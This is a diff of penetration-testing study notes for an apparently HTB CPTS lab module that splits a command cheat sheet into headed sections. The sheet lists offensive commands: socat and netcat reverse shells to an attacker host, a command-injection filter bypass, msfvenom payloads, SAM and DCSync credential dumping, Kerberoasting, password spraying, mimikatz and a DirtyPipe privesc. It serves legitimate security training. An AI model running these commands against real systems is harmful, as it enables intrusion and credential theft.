@@ -11,23 +11,30 @@ This module ties together nearly every skill from the 27 preceding CPTS modules 
 - **Treat the lab like a real client network**: minimally invasive actions, log every change (accounts created, passwords reset, SPNs set), clean up afterward, note what couldn't be cleaned in report appendices.
 
 ## Tools & Commands
+### External recon
+
 ```
-# ---- External recon ----
 nmap --open -oA scan -iL scope.txt                      # top-1000 quick sweep
 nmap -p- -A -oA full_scan <ip>                           # full aggressive scan
 dig axfr <domain> @<ns-ip>                                # DNS zone transfer
 curl -I -H 'Host: invalid.domain.local' http://<ip>       # baseline content-length for vhost fuzzing
 ffuf -w subdomains.txt -u http://<ip> -H 'Host: FUZZ.inlanefreight.local' -fs <baseline-size>
 sudo tee -a /etc/hosts <<< "<ip> sub.inlanefreight.local"
+```
 
-# ---- Service enum ----
+### Service enum
+
+```
 nc -nv <ip> 25                                            # banner grab
 telnet <ip> 25; VRFY root                                 # SMTP user enum
 nmap --script smtp-open-relay -p25 <ip>
 rpcinfo -p <ip>
 EyeWitness -f subdomains.txt -d out_dir                   # mass vhost screenshotting
+```
 
-# ---- Web exploitation ----
+### Web exploitation
+
+```
 gobuster dir -u http://<ip> -w common.txt -x php
 curl -X OPTIONS http://<ip>/upload.php -v                 # check allowed HTTP verbs
 curl -X TRACK http://<ip>/upload.php -H 'X-Custom-IP-Authorization: 127.0.0.1'
@@ -35,25 +42,37 @@ wpscan --url http://<ip> -e ap,u
 wpscan -P passwords.txt -U <user> --url http://<ip>
 sqlmap -r sqli_request.txt --dbms=mysql -p searchitem
 hydra -l admin -P wordlist.txt <ip> http-post-form "/login:user=^USER^&pass=^PASS^:F=incorrect"
+```
 
-# ---- Command injection filter bypass ----
+### Command injection filter bypass
+
+```
 curl 'http://<ip>/ping.php?ip=127.0.0.1%0a'"'"'i'"'"'d'         # newline op + quote-split blacklisted word
 which socat                                                # check for an unfiltered transport tool
+```
 
-# ---- Initial access / shell stabilization ----
+### Initial access / shell stabilization
+
+```
 socat TCP4:<attacker-ip>:8443 EXEC:/bin/bash               # reverse shell via socat (payload on target)
 nc -nvlp 8443                                               # catch it
 socat file:`tty`,raw,echo=0 tcp-listen:4443                 # listener for a full TTY
 socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:<attacker-ip>:4443   # run on target
+```
 
-# ---- Linux post-ex / privesc ----
+### Linux post-ex / privesc
+
+```
 aureport --tty | less                                       # audit log, find leaked creds in history
 su <user>                                                    # escalate with leaked password
 sudo -l                                                      # check sudo rights
 LFILE=/root/.ssh/id_rsa; sudo /usr/bin/openssl enc -in $LFILE   # GTFOBins openssl file read
 ssh -i stolen_key root@<ip>
+```
 
-# ---- Pivoting: SSH dynamic / local / remote forwarding ----
+### Pivoting: SSH dynamic / local / remote forwarding
+
+```
 ssh -D 8081 -i key root@<pivot-ip>                           # dynamic (SOCKS) port fwd
 # /etc/proxychains.conf -> socks4 127.0.0.1 8081
 proxychains nmap -sT -p21,22,80,8080 <internal-ip>
@@ -61,29 +80,41 @@ ssh -i key -L 13389:<target>:3389 root@<pivot-ip>             # local port fwd (
 xfreerdp /v:127.0.0.1:13389 /u:user /p:pass /drive:home,"/local/tools"
 ssh -i key -R 172.16.8.120:443:0.0.0.0:7000 root@<pivot-ip> -vN   # remote/reverse port fwd
 # requires GatewayPorts yes in /etc/ssh/sshd_config on the pivot (root needed), then: service sshd reload
+```
 
-# ---- Pivoting: Metasploit alternative ----
+### Pivoting: Metasploit alternative
+
+```
 msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=<ip> LPORT=443 -f elf > shell.elf
 use post/multi/manage/autoroute; set SESSION 1; set SUBNET 172.16.8.0; run
 use post/multi/gather/ping_sweep; set RHOSTS 172.16.8.0/23; set SESSION 1; run
 use auxiliary/server/socks_proxy; set SRVPORT 9050; set VERSION 4a; run
 portfwd add -R -l 8443 -p 1234 -L <attacker-ip>               # Meterpreter remote port fwd for double pivot
+```
 
-# ---- Host/AD enumeration once pivoted ----
+### Host/AD enumeration once pivoted
+
+```
 proxychains enum4linux -U -P <dc-ip>                         # SMB null session
 proxychains showmount -e <nfs-ip>                              # NFS exports
 mount -t nfs <ip>:/EXPORT /mnt/point
 proxychains crackmapexec smb <ip> -u user -p pass
 proxychains crackmapexec smb <dc-ip> -u user -p pass -M spider_plus --share 'Department Shares'
 proxychains smbclient -U user '//<ip>/share'
+```
 
-# ---- DNN / Windows app exploitation + privesc ----
+### DNN / Windows app exploitation + privesc
+
+```
 # SQL console: EXEC sp_configure 'show advanced options','1'; RECONFIGURE; EXEC sp_configure 'xp_cmdshell','1'; RECONFIGURE
 PrintSpoofer64.exe -c "C:\path\nc.exe <ip> 443 -e cmd"          # SeImpersonate -> SYSTEM
 reg save HKLM\SYSTEM SYSTEM.SAVE; reg save HKLM\SECURITY SECURITY.SAVE; reg save HKLM\SAM SAM.SAVE
 secretsdump.py LOCAL -system SYSTEM.SAVE -sam SAM.SAVE -security SECURITY.SAVE
+```
 
-# ---- AD lateral movement / abuse ----
+### AD lateral movement / abuse
+
+```
 SharpHound.exe -c All                                          # collect, then ingest in BloodHound
 Set-DomainUserPassword -Identity user -AccountPassword (ConvertTo-SecureString 'P@ss!' -AsPlainText -Force)
 Get-DomainUser * -SPN | Select samaccountname                  # Kerberoastable accounts
@@ -92,20 +123,32 @@ hashcat -m 13100 spns.txt rockyou.txt                           # crack Kerberoa
 Invoke-DomainPasswordSpray -Password Welcome1                   # password spraying
 Get-DomainUser * | select samaccountname,description | ?{$_.Description -ne $null}   # AD description field creds
 Snaffler.exe -s -d domain.local -o snaffler.log -v data
+```
 
-# ---- Targeted Kerberoasting abuse (GenericWrite) ----
+### Targeted Kerberoasting abuse (GenericWrite)
+
+```
 Set-DomainObject -credential $Cred -Identity target_user -SET @{serviceprincipalname='fake/SPN'} -Verbose
 proxychains GetUserSPNs.py -dc-ip <dc-ip> DOMAIN/mssqladm -request-user target_user
+```
 
-# ---- DCSync abuse (GenericAll over a privileged group) ----
+### DCSync abuse (GenericAll over a privileged group)
+
+```
 $group = Convert-NameToSid "Server Admins"
 Add-DomainGroupMember -Identity $group -Members 'user' -Credential $cred -verbose
 proxychains secretsdump.py user@<dc-ip> -just-dc-ntlm
+```
 
-# ---- Linux local privesc on pivoted host ----
+### Linux local privesc on pivoted host
+
+```
 gcc dirtypipe.c -o dirtypipe && ./dirtypipe /usr/lib/openssh/ssh-keysign   # CVE-2022-0847
+```
 
-# ---- Windows local privesc on pivoted host ----
+### Windows local privesc on pivoted host
+
+```
 mimikatz.exe                                                     # privilege::debug ; token::elevate ; lsadump::secrets
 # Sysax Scheduled Service (non-standard local app) -> triggered task running as SYSTEM with no "run as user" -> add local admin
 ```
